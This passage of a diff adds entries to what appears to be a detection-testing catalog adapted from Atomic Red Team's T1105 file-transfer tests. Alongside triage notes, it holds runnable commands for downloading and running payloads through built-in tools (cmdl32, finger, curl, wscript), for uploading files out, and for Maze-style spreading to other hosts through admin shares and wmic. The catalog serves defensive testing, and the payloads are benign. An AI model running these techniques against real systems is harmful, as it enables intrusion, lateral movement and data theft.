+      it sends, smuggling a file over the whois protocol. Needs a listener (for example nc -l) on remote_host:remote_port
+      that sends data.
+    source:
+      type: art
+      art_guid: c99a829f-0bb8-4187-b2c6-d47d1df74cab
+      art_name: whois file download
+      changes: Skipped until a listener is reachable (ART's default points at localhost, where nothing listens); output
+        file starts with simtest; success checks data was received; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      remote_host:
+        description: Host running the listener. Required.
+        type: string
+        default: ''
+      remote_port:
+        description: Listener port.
+        type: integer
+        default: 8443
+      output_file:
+        description: Where received data is saved.
+        type: path
+        default: /tmp/simtest-T1105.whois.out
+      query:
+        description: Text sent as the whois query.
+        type: string
+        default: Hello from SimTest T1105
+      timeout:
+        description: Seconds to wait for data.
+        type: integer
+        default: 5
+    dependencies:
+      - check: command -v whois >/dev/null 2>&1 && command -v timeout >/dev/null 2>&1
+        shell: sh
+        description: whois and timeout are installed
+      - check: '[ -n "#{remote_host}" ] && nc -z -w 5 "#{remote_host}" #{remote_port}'
+        shell: sh
+        description: A listener is reachable on remote_host:remote_port (needs nc)
+    execute:
+      shell: sh
+      command: |
+        timeout --preserve-status #{timeout} whois -h #{remote_host} -p #{remote_port} "#{query}" > "#{output_file}"
+        [ -s "#{output_file}" ] || { echo "no data was received" >&2; exit 1; }
+    success_criteria: whois connects and receives data, which is saved to output_file.
+    cleanup:
+      shell: sh
+      command: rm -rf "#{output_file}"
+      verify: '[ ! -e "#{output_file}" ]'
+    analyst_notes:
+      triage: whois connecting to ports other than 43, or to hosts that are not WHOIS servers.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: d2532317-280e-4798-9de2-c20d84b2b348
+    name: File downloaded with DownloadString and opened
+    description: Downloads text with WebClient.DownloadString, saves it with Out-File, and opens it with Invoke-Item
+      (which starts the default text editor). Cleanup closes that editor window.
+    source:
+      type: art
+      art_guid: 54a4daf1-71df-4383-9ba7-f1a295d8b6d2
+      art_name: File Download via PowerShell
+      changes: The output goes to %TEMP% instead of the current folder; cleanup closes the editor window the test
+        opened and deletes the file; success and cleanup are checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      target_remote_file:
+        description: File to download.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/4042cb3433bce024e304500dcfe3c5590571573a/LICENSE.txt
+      output_file:
+        description: Where the text is saved.
+        type: path
+        default: $env:TEMP\simtest-LICENSE.txt
+    dependencies:
+      - check: try { Invoke-WebRequest -Uri "#{target_remote_file}" -Method Head -UseBasicParsing -TimeoutSec 15 |
+          Out-Null; exit 0 } catch { exit 1 }
+        shell: powershell
+        description: The download URL is reachable
+    execute:
+      shell: powershell
+      command: |
+        (New-Object Net.WebClient).DownloadString('#{target_remote_file}') | Out-File "#{output_file}"; Invoke-Item "#{output_file}"
+        if (-not (Test-Path "#{output_file}")) { Write-Error "the file was not written"; exit 1 }
+    success_criteria: The text is downloaded, saved to output_file, and opened.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        Get-Process -ErrorAction SilentlyContinue | Where-Object { $_.MainWindowTitle -like "*simtest-LICENSE*" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        Remove-Item "#{output_file}" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{output_file}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: powershell.exe downloading content and immediately opening it; Invoke-Item on downloaded files.
+      false_positives: Admin scripts.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 27a039c8-f7c6-4ff6-b3ff-1339eceab801
+    name: Data downloaded with finger.exe
+    description: Uses the built-in finger.exe to fetch data from a finger server (TCP 79), a known way to pull Base64-encoded
+      payloads. Needs a finger-style listener on remote_host.
+    source:
+      type: art
+      art_guid: 5f507e45-8411-4f99-84e7-e38530c45d01
+      art_name: File download with finger.exe on Windows
+      changes: Skipped until a server is reachable on port 79 (ART's default points at localhost, where nothing listens);
+        the exit code is the success check.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      remote_host:
+        description: Host running the finger listener. Required.
+        type: string
+        default: ''
+    dependencies:
+      - check: if ("#{remote_host}" -and (Test-NetConnection -ComputerName "#{remote_host}" -Port 79 -InformationLevel
+          Quiet -WarningAction SilentlyContinue)) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: A finger server is reachable on remote_host port 79
+    execute:
+      shell: cmd
+      command: |
+        finger base64_filedata@#{remote_host}
+    success_criteria: finger.exe connects and prints the data the server returns.
+    cleanup:
+      shell: cmd
+      command: echo Nothing to clean up
+    analyst_notes:
+      triage: finger.exe making outbound connections is almost always malicious today.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: df04126c-b1d8-4912-98c1-f968ab727e0a
+    name: File downloaded with the IME dictionary tool IMEWDBLD.exe
+    description: Uses IMEWDBLD.exe, a Microsoft IME dictionary tool, to fetch a URL; the file lands in the INetCache
+      folder.
+    source:
+      type: art
+      art_guid: 1a02df58-09af-4064-a765-0babe1a0d1e2
+      art_name: Download a file with IMEWDBLD.exe
+      changes: The URL is pinned to a fixed ART commit; skipped where IMEWDBLD.exe is missing; success checks the
+        file reached INetCache; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      remote_url:
+        description: File to download.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1105/T1105.yaml
+      file_name:
+        description: Start of the downloaded file's name.
+        type: string
+        default: T1105
+    dependencies:
+      - check: if (Test-Path "$env:SystemRoot\System32\IME\SHARED\IMEWDBLD.exe") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: IMEWDBLD.exe exists
+      - check: try { Invoke-WebRequest -Uri "#{remote_url}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null;
+          exit 0 } catch { exit 1 }
+        shell: powershell
+        description: The download URL is reachable
+    execute:
+      shell: powershell
+      command: |
+        & "$env:SystemRoot\System32\IME\SHARED\IMEWDBLD.exe" #{remote_url}
+        Start-Sleep -Seconds 3
+        $hit = Get-ChildItem -Path "$env:LOCALAPPDATA\Microsoft\Windows\INetCache\" -Include #{file_name}* -Recurse -Force -File -ErrorAction SilentlyContinue
+        if (-not $hit) { Write-Error "the file did not reach INetCache"; exit 1 }
+    success_criteria: IMEWDBLD downloads the URL into INetCache.
+    cleanup:
+      shell: powershell
+      command: 'Get-ChildItem -Path "$env:LOCALAPPDATA\Microsoft\Windows\INetCache\" -Include #{file_name}* -Recurse
+        -Force -File -ErrorAction SilentlyContinue | Remove-Item -Force -ErrorAction SilentlyContinue'
+      verify: 'if (Get-ChildItem -Path "$env:LOCALAPPDATA\Microsoft\Windows\INetCache\" -Include #{file_name}* -Recurse
+        -Force -File -ErrorAction SilentlyContinue) { exit 1 } else { exit 0 }'
+    analyst_notes:
+      triage: IMEWDBLD.exe making network connections.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 43506851-7000-4bb5-aac7-239323a6d3c6
+    name: DLL downloaded with curl.exe to several staging folders
+    description: 'Uses the built-in curl.exe (with -k, ignoring certificate errors) to download a DLL into folders
+      malware favours: Public Music, ProgramData and %TEMP%.'
+    source:
+      type: art
+      art_guid: 2b080b99-0deb-4d51-af0f-833d37c4ca6a
+      art_name: Curl Download File
+      changes: Skipped where curl.exe is missing; success checks all three copies; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      file_download:
+        description: File to download.
+        type: url
+        default: https://github.com/redcanaryco/atomic-red-team/raw/058b5c2423c4a6e9e226f4e5ffa1a6fd9bb1a90e/atomics/T1218.010/bin/AllTheThingsx64.dll
+      curl_path:
+        description: Path to curl.exe.
+        type: path
+        default: C:\Windows\System32\Curl.exe
+    dependencies:
+      - check: if exist "#{curl_path}" (exit /b 0) else (exit /b 1)
+        shell: cmd
+        description: curl.exe exists at curl_path
+      - check: try { Invoke-WebRequest -Uri "#{file_download}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null;
+          exit 0 } catch { exit 1 }
+        shell: powershell
+        description: The download URL is reachable
+    execute:
+      shell: cmd
+      command: |
+        #{curl_path} -k #{file_download} -o c:\users\public\music\allthethingsx64.dll || exit /b 1
+        #{curl_path} -k #{file_download} --output c:\users\public\music\allthethingsx64.dll || exit /b 1
+        #{curl_path} -k #{file_download} -o c:\programdata\allthethingsx64.dll || exit /b 1
+        #{curl_path} -k #{file_download} -o %Temp%\allthethingsx64.dll || exit /b 1
+    success_criteria: curl downloads the DLL to all three folders.
+    cleanup:
+      shell: cmd
+      command: |
+        del /q "c:\users\public\music\allthethingsx64.dll" >nul 2>&1
+        del /q "c:\programdata\allthethingsx64.dll" >nul 2>&1
+        del /q "%Temp%\allthethingsx64.dll" >nul 2>&1
+      verify: |
+        if exist "c:\users\public\music\allthethingsx64.dll" exit /b 1
+        if exist "c:\programdata\allthethingsx64.dll" exit /b 1
+        if exist "%Temp%\allthethingsx64.dll" exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: curl.exe writing executables or DLLs to Public, ProgramData or Temp; -k (insecure) on the command line.
+      false_positives: Developers using curl.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 6df381cb-ef09-494d-bec9-5a75ed185746
+    name: File uploaded with curl.exe four ways
+    description: Uploads a small test file with curl.exe using -T, --upload-file, -d and --data, as attackers do to
+      exfiltrate data or stage files on a server. The default destination is ART's www.example.com; the file only
+      contains a test line.
+    source:
+      type: art
+      art_guid: 635c9a38-6cbf-47dc-8615-3810bc1167cf
+      art_name: Curl Upload File
+      changes: The test file is created by the test in %TEMP%; skipped where curl.exe is missing; each upload's exit
+        code is checked; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      curl_path:
+        description: Path to curl.exe.
+        type: path
+        default: C:\Windows\System32\Curl.exe
+      remote_destination:
+        description: Where to upload.
+        type: string
+        default: www.example.com
+      file_path:
+        description: Test file to upload.
+        type: path
+        default: '%TEMP%\simtest-upload.txt'
+    dependencies:
+      - check: if exist "#{curl_path}" (exit /b 0) else (exit /b 1)
+        shell: cmd
+        description: curl.exe exists at curl_path
+    execute:
+      shell: cmd
+      command: |
+        echo SimTest upload test file> "#{file_path}"
+        #{curl_path} -T "#{file_path}" #{remote_destination} || exit /b 1
+        #{curl_path} --upload-file "#{file_path}" #{remote_destination} || exit /b 1
+        #{curl_path} -d "#{file_path}" #{remote_destination} || exit /b 1
+        #{curl_path} --data "#{file_path}" #{remote_destination} || exit /b 1
+    success_criteria: All four curl uploads complete.
+    cleanup:
+      shell: cmd
+      command: |
+        del /q "#{file_path}" >nul 2>&1
+      verify: |
+        if exist "#{file_path}" exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: curl.exe with -T, --upload-file or -d @file to external hosts.
+      false_positives: Developers using curl.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 9e471afb-9da8-4f3b-8ab3-01efb96dfe4e
+    name: Executable downloaded with cmdl32.exe and run
+    description: 'Abuses the Connection Manager tool cmdl32.exe: a crafted profile''s UpdateUrl makes it download
+      a file into %TMP%, where denying delete rights keeps the temporary download. The test then renames and runs
+      it. The payload is ART''s T1055.exe (a benign process-injection demo). Run only on lab hosts.'
+    source:
+      type: art
+      art_guid: d239772b-88e2-4a2e-8473-897503401bcc
+      art_name: Download a file with Microsoft Connection Manager Auto-Download
+      changes: ART's batch file is inlined; the payload URL is pinned to a fixed ART commit; instead of killing every
+        Notepad and Calculator on the machine (ART's taskkill), only processes the test started are closed; success
+        checks the download happened; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      payload_url:
+        description: Payload cmdl32 downloads.
+        type: url
+        default: https://github.com/redcanaryco/atomic-red-team/raw/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1055.004/bin/T1055.exe
+    dependencies:
+      - check: try { Invoke-WebRequest -Uri "#{payload_url}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null;
+          exit 0 } catch { exit 1 }
+        shell: powershell
+        description: The download URL is reachable
+    execute:
+      shell: powershell
+      command: |
+        $before = @(Get-Process notepad, Calculator, CalculatorApp -ErrorAction SilentlyContinue | ForEach-Object Id)
+        $dir = "$env:TEMP\T1105"
+        New-Item -ItemType Directory -Force -Path $dir | Out-Null
+        icacls $dir /deny "${env:USERNAME}:(OI)(CI)(DE,DC)" | Out-Null
+        @("[Connection Manager]", "CMSFile=setting.txt", "ServiceName=SimTestService_CMD", "TunnelFile=setting.txt", "[Settings]", "UpdateUrl=#{payload_url}") | Set-Content -Path "$dir\setting.txt"
+        $env:tmp = $dir
+        cmdl32 /vpn /lan "$dir\setting.txt"
+        icacls $dir /remove:d $env:USERNAME | Out-Null
+        $tmp = Get-ChildItem -Path $dir -Filter *.tmp | Select-Object -First 1
+        if (-not $tmp) { Write-Error "cmdl32 did not download the file (blocked?)"; exit 1 }
+        Move-Item $tmp.FullName "$dir\file.exe" -Force
+        Start-Process "$dir\file.exe"
+        Start-Sleep -Seconds 10
+        Get-Process notepad, Calculator, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains $_.Id } | Stop-Process -Force -ErrorAction SilentlyContinue
+      timeout_seconds: 600
+    success_criteria: cmdl32 downloads the payload into the folder, and it is renamed and started.
+    cleanup:
+      shell: powershell
+      command: |
+        icacls "$env:TEMP\T1105" /remove:d $env:USERNAME 2>$null | Out-Null
+        Remove-Item "$env:TEMP\T1105" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\T1105") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: cmdl32.exe making network connections or reading profiles outside Program Files.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 262868e7-7c99-44c8-af6d-abc0824fc1fc
+    name: Binary pushed to other hosts and run with WMIC (Maze-style propagation)
+    description: 'Emulates Maze ransomware''s spreading script: for each reachable host in a list, copies a binary
+      to its admin share and runs it remotely with wmic process call create (through regsvr32). The default binary
+      is cmd.exe. Set --arg machines=host1,host2; needs admin rights on those hosts. Run only in a lab.'
+    source:
+      type: art
+      art_guid: 70f4d07c-5c3e-4d53-bb0a-cdf3ada14baf
+      art_name: MAZE Propagation Script
+      changes: The host list is an input instead of a file in the ART folder; the copied file is named SimTest.exe;
+        lists are kept in %TEMP%; skipped until hosts are given; success checks at least one host was reached; cleanup
+        stops the remote process and deletes the copies and is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      machines:
+        description: Comma-separated hosts to spread to. Required.
+        type: string
+        default: ''
+      binary_file:
+        description: Binary to copy.
+        type: path
+        default: $env:comspec
+      exe_remote_folder:
+        description: Path on the remote drive.
+        type: path
+        default: \Windows\Temp\SimTest.exe
+      remote_drive_letter:
+        description: Remote drive letter.
+        type: string
+        default: C
+    dependencies:
+      - check: if ("#{machines}" -and (Test-Path "#{binary_file}") -and (Get-Command wmic -ErrorAction SilentlyContinue))
+          { exit 0 } else { exit 1 }
+        shell: powershell
+        description: machines is set, binary_file exists and wmic.exe is installed
+    execute:
+      shell: powershell
+      command: |
+        $completed = "$env:TEMP\simtest-maze-completed.txt"
+        Remove-Item $completed -ErrorAction SilentlyContinue
+        foreach ($machine in ("#{machines}" -split "," | ForEach-Object { $_.Trim() } | Where-Object { $_ })) {
+            if (Test-Connection -Count 1 -ComputerName $machine -Quiet) {
+                cmd /c copy "#{binary_file}" "\\$machine\#{remote_drive_letter}$#{exe_remote_folder}"
+                Add-Content -Path $completed -Value $machine
+                wmic /node:"$machine" process call create "regsvr32.exe /i #{remote_drive_letter}:#{exe_remote_folder}"
+            } else { Write-Output "offline: $machine" }
+        }
+        if (-not (Test-Path $completed)) { Write-Error "no host was reachable"; exit 1 }
+      timeout_seconds: 900
+    success_criteria: The binary is copied to at least one reachable host and started there.
+    cleanup:
+      shell: powershell
+      command: |
+        $completed = "$env:TEMP\simtest-maze-completed.txt"
+        if (Test-Path $completed) {
+            foreach ($machine in Get-Content $completed) {
+                wmic /node:"$machine" process where name='"regsvr32.exe"' call terminate | Out-Null
+                Remove-Item -Path "\\$machine\#{remote_drive_letter}$#{exe_remote_folder}" -Force -ErrorAction SilentlyContinue
+            }
+        }
+      verify: |
+        $completed = "$env:TEMP\simtest-maze-completed.txt"
+        if (Test-Path $completed) {
+            foreach ($machine in Get-Content $completed) { if (Test-Path "\\$machine\#{remote_drive_letter}$#{exe_remote_folder}") { exit 1 } }
+            Remove-Item $completed -Force
+        }
+        exit 0
+    analyst_notes:
+      triage: Files written to ADMIN$/C$ on many hosts followed by wmic process call create from one source.
+      false_positives: Software deployment tools (use their own service accounts).
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: e782cfe9-0caf-4e48-8508-d6362962c1dd
+    name: Folder pulled from a UNC path into a zip with PrintBrm.exe
+    description: Uses the Printer Migration tool PrintBrm.exe to back up a folder reached over a UNC path into a zip
+      file, a little-known way to move files.
+    source:
+      type: art
+      art_guid: 49845fc1-7961-4590-a0f0-3dbcf065ae7e
+      art_name: Printer Migration Command-Line Tool UNC share folder into a zip file
+      changes: Backs up a folder the test creates (ART points at the ART install folder, which may not exist); the
+        zip stays in %TEMP%; skipped where PrintBrm.exe is missing; success and cleanup are checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      Path_PrintBrm:
+        description: Path to PrintBrm.exe.
+        type: path
+        default: C:\Windows\System32\spool\tools\PrintBrm.exe
+    dependencies:
+      - check: if (Test-Path "#{Path_PrintBrm}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: PrintBrm.exe exists
+    execute:
+      shell: powershell
+      command: |
+        $src = "$env:TEMP\simtest-printbrm-src"
+        New-Item -ItemType Directory -Force -Path $src | Out-Null
+        Set-Content -Path "$src\simtest.txt" -Value "SimTest"
+        $unc = "\\127.0.0.1\" + ($src -replace "^([A-Za-z]):", '$1$')
+        Remove-Item "$env:TEMP\PrintBrm.zip" -ErrorAction SilentlyContinue
+        & "#{Path_PrintBrm}" -b -d "$unc" -f "$env:TEMP\PrintBrm.zip" -O FORCE
+        if (-not (Test-Path "$env:TEMP\PrintBrm.zip")) { Write-Error "PrintBrm wrote no zip"; exit 1 }
+    success_criteria: PrintBrm reads the folder over the UNC path and writes PrintBrm.zip.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\PrintBrm.zip" -Recurse -Force -ErrorAction SilentlyContinue
+        Remove-Item "$env:TEMP\simtest-printbrm-src" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\PrintBrm.zip") -or (Test-Path "$env:TEMP\simtest-printbrm-src")) { exit 1
+        } else { exit 0 }
+    analyst_notes:
+      triage: PrintBrm.exe run outside printer migrations, especially with UNC sources.
+      false_positives: Print server migrations.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 1ce7ca9e-571b-4d82-b067-bc7ef284fad7
+    name: File copied with replace.exe
+    description: Uses replace.exe, an old built-in file-replacement tool, to copy a file into %TEMP%.
+    source:
+      type: art
+      art_guid: 54782d65-12f0-47a5-b4c1-b70ee23de6df
+      art_name: Lolbas replace.exe use to copy file
+      changes: The cab file comes from the hash-pinned manifest; success and cleanup are checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      Path_replace:
+        description: Path to replace.exe.
+        type: path
+        default: C:\Windows\System32\replace.exe
+    dependencies:
+      - tool: art-redcanary-cab
+    execute:
+      shell: cmd
+      command: |
+        del %TEMP%\redcanary.cab >nul 2>&1
+        #{Path_replace} "#{tool:art-redcanary-cab}" %TEMP% /A
+        if not exist %TEMP%\redcanary.cab exit /b 1
+    success_criteria: replace.exe copies redcanary.cab into %TEMP%.
+    cleanup:
+      shell: cmd
+      command: |
+        del /q "%TEMP%\redcanary.cab" >nul 2>&1
+      verify: |
+        if exist "%TEMP%\redcanary.cab" exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: replace.exe is almost never used legitimately today.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 9e81d079-7b8f-40dc-8c57-1666276da8b3
+    name: File copied from a UNC path with replace.exe
+    description: Uses replace.exe to copy a file from a UNC path (\\127.0.0.1\c$) into %TEMP%.
+    source:
+      type: art
+      art_guid: ed0335ac-0354-400c-8148-f6151d20035a
+      art_name: Lolbas replace.exe use to copy UNC file
+      changes: The cab file comes from the hash-pinned manifest and is reached through the local admin share; success
+        and cleanup are checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      Path_replace:
+        description: Path to replace.exe.
+        type: path
+        default: C:\Windows\System32\replace.exe
+    dependencies:
+      - tool: art-redcanary-cab
+    execute:
+      shell: powershell
+      command: |
+        $unc = "\\127.0.0.1\" + ("#{tool:art-redcanary-cab}" -replace "^([A-Za-z]):", '$1$')
+        Remove-Item "$env:TEMP\redcanary.cab" -ErrorAction SilentlyContinue
+        & "#{Path_replace}" $unc $env:TEMP /A
+        if (-not (Test-Path "$env:TEMP\redcanary.cab")) { Write-Error "replace.exe did not copy the file"; exit 1 }
+    success_criteria: replace.exe copies the file from the UNC path into %TEMP%.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\redcanary.cab" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\redcanary.cab")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: replace.exe with UNC paths.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 4c9fc219-1f47-4397-94a9-67b81652d4df
+    name: Data sent and received with certreq.exe -Post
+    description: Uses certreq.exe -Post to send a file (win.ini) to a URL and save the response, a way to both upload
+      and download with a signed binary. The default URL is ART's https://example.com.
+    source:
+      type: art
+      art_guid: 6fdaae87-c05b-42f8-842e-991a74e8376b
+      art_name: certreq download
+      changes: Response file starts with simtest; success checks a response was saved; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      remote_file:
+        description: URL to post to.
+        type: url
+        default: https://example.com
+      local_path:
+        description: Where the response is saved.
+        type: path
+        default: '%temp%\simtest-certreq.txt'
+    execute:
+      shell: cmd
+      command: |
+        certreq.exe -Post -config #{remote_file} c:\windows\win.ini "#{local_path}"
+        if not exist "#{local_path}" exit /b 1
+    success_criteria: certreq posts the file and saves the server's response to local_path.
+    cleanup:
+      shell: cmd
+      command: |
+        del /q "#{local_path}" >nul 2>&1
+      verify: |
+        if exist "#{local_path}" exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: certreq.exe -Post or -config with http(s) URLs.
+      false_positives: Rare; certificate enrolment uses certreq with CA configs, not web URLs.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: af10e214-f3be-4f1f-98e7-939b38adc648
+    name: File downloaded by a VBScript run with wscript
+    description: Runs a VBScript with wscript.exe that downloads a file with WinHttpRequest and saves it with ADODB.Stream.
+    source:
+      type: art
+      art_guid: 97116a3f-efac-4b26-8336-b9cb18c45188
+      art_name: Download a file using wscript
+      changes: ART's script is written inline with a pinned URL and an absolute save path (ART saves to the current
+        folder); success and cleanup are checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      remote_file:
+        description: File to download.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/LICENSE.txt
+    dependencies:
+      - check: try { Invoke-WebRequest -Uri "#{remote_file}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null;
+          exit 0 } catch { exit 1 }
+        shell: powershell
+        description: The download URL is reachable
+    execute:
+      shell: cmd
+      command: |
+        > "%TEMP%\simtest-download.vbs" echo Set objWinHttp = CreateObject("WinHttp.WinHttpRequest.5.1")
+        >> "%TEMP%\simtest-download.vbs" echo objWinHttp.open "GET", "#{remote_file}", False
+        >> "%TEMP%\simtest-download.vbs" echo objWinHttp.send ""
+        >> "%TEMP%\simtest-download.vbs" echo Set BinaryStream = CreateObject("ADODB.Stream")
+        >> "%TEMP%\simtest-download.vbs" echo BinaryStream.Type = 1
+        >> "%TEMP%\simtest-download.vbs" echo BinaryStream.Open
+        >> "%TEMP%\simtest-download.vbs" echo BinaryStream.Write objWinHttp.responseBody
+        >> "%TEMP%\simtest-download.vbs" echo BinaryStream.SaveToFile "%TEMP%\simtest-license.txt", 2
+        wscript.exe "%TEMP%\simtest-download.vbs"
+        if not exist "%TEMP%\simtest-license.txt" exit /b 1
+    success_criteria: wscript runs the script and it saves the downloaded file.
+    cleanup:
+      shell: cmd
+      command: |
+        del /q "%TEMP%\simtest-download.vbs" >nul 2>&1
+        del /q "%TEMP%\simtest-license.txt" >nul 2>&1
+      verify: |
+        if exist "%TEMP%\simtest-download.vbs" exit /b 1
+        if exist "%TEMP%\simtest-license.txt" exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: wscript.exe or cscript.exe making HTTP requests and writing files.
+      false_positives: Legacy logon scripts.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 1149409f-f6ea-4563-a856-59512361fbdb
+    name: Script downloaded with curl and run (Linux)
+    description: Downloads a shell script with curl, makes it executable and runs it. The script only prints a hello
+      message.
+    source:
+      type: art
+      art_guid: bdc373c5-e9cf-4563-8a7b-a9ba720a90f3
+      art_name: Linux Download File and Run
+      changes: The download URL is pinned to a fixed ART commit instead of master; ART pipes chmod into bash, so the
+        script can run before it is executable; this version runs the steps in order in its own folder; success checks
+        the script's output; cleanup is verified.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      remote_url:
+        description: Script to download.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1105/src/atomic.sh
+      payload_name:
+        description: Downloaded file name.
+        type: string
+        default: atomic.sh
+      work_folder:
+        description: Folder to download into.
+        type: path
+        default: /tmp/simtest-curl-run
+    dependencies:
+      - check: command -v curl >/dev/null 2>&1
+        shell: sh
+        description: curl is installed
+    execute:
+      shell: sh
+      command: |
+        mkdir -p "#{work_folder}" && cd "#{work_folder}" || exit 1
+        curl -sO #{remote_url} && chmod +x #{payload_name} && out=$(bash #{payload_name}) || exit 1
+        echo "$out"
+        echo "$out" | grep -q "Hello From Atomic Red Team" || exit 1
+    success_criteria: The script downloads, runs and prints its hello message.
+    cleanup:
+      shell: sh
+      command: rm -rf "#{work_folder}"
+      verify: '[ ! -e "#{work_folder}" ]'
+    analyst_notes:
